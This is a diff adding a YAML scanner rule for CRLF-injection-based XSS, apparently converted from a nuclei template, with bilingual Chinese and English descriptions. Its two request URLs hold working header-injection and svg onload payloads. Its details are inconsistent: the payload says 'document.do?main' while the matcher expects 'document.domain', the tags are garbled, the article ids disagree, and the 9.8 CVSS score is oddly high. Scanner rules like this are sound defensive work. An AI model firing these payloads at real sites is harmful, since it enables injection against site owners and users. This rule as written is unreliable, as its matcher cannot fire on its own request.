@@ -1,0 +1,80 @@
+Id:
+VulnIde: 'vuln-Tss-13978'
+Name: 'XSS_CRLF_Injection'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/%0d%0aContent-Length:35%0d%0aX-XSS-Protection:0%0d%0a%0d%0a23%0d%0a<svg%20onload=alert(document.do?main)>%0d%0a0%0d%0a/%2e%2e'
+    Headers: |-
+      Accept: */*
+      Pragma: no-cache
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/97.0.4692.71 Safari/537.36
+    Remark: 'nuclei 语料原始请求（已归一化）'
+  - Method: GET
+    Url: '/%0d%0aContent-Length:35%0d%0aX-XSS-Protection:0%0d%0a%0d%0a23%0d%0a<svg%20onload=alert(document.do?main)>%0d%0a0%0d%0a/%2f%2e%2e'
+    Headers: |-
+      Accept: */*
+      Pragma: no-cache
+      Content-Type: application/x-www-form-urlencoded
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/97.0.4692.71 Safari/537.36
+    Remark: 'nuclei 语料原始请求（已归一化）'
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: status
+    Condition: contains_any
+    Content: |-
+      200
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_all
+    Content: |-
+      <svg onload=alert(document.domain)>
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-79'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】XSS_CRLF_Injection
+  
+  【复现要点】附件为 nuclei 格式 POC（xsssql/aid-26785），请求与匹配规则由 nuclei 模板归一化转换：请求序列 2 步，匹配规则 2 条。标签：x,s,s,,,c,r,l,f
+  
+  【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+  【语料来源】xsssql（xsssql/aid-26785）
+Solution: |-
+  对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=126785
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: XSS_CRLF_Injection
+    Description: |
+      【语料描述】XSS_CRLF_Injection
+      
+      【复现要点】附件为 nuclei 格式 POC（xsssql/aid-26785），请求与匹配规则由 nuclei 模板归一化转换：请求序列 2 步，匹配规则 2 条。标签：x,s,s,,,c,r,l,f
+      
+      【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+      【语料来源】xsssql（xsssql/aid-26785）
+    Solution: |
+      对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: XSS_CRLF_Injection
+    Description: |
+      [Corpus] XSS_CRLF_Injection (xsssql aid-26785). Converted from a nuclei-format POC attached to the article; 2 normalized request step(s) and 2 matcher rule(s). Tags: x,s,s,,,c,r,l,f.
+    Solution: |
+      Escape all user-controlled output by context (HTML/attribute/JS encoding); sanitize rich text with server-side allowlists; configure CSP.
+    AffectedProducts: ""
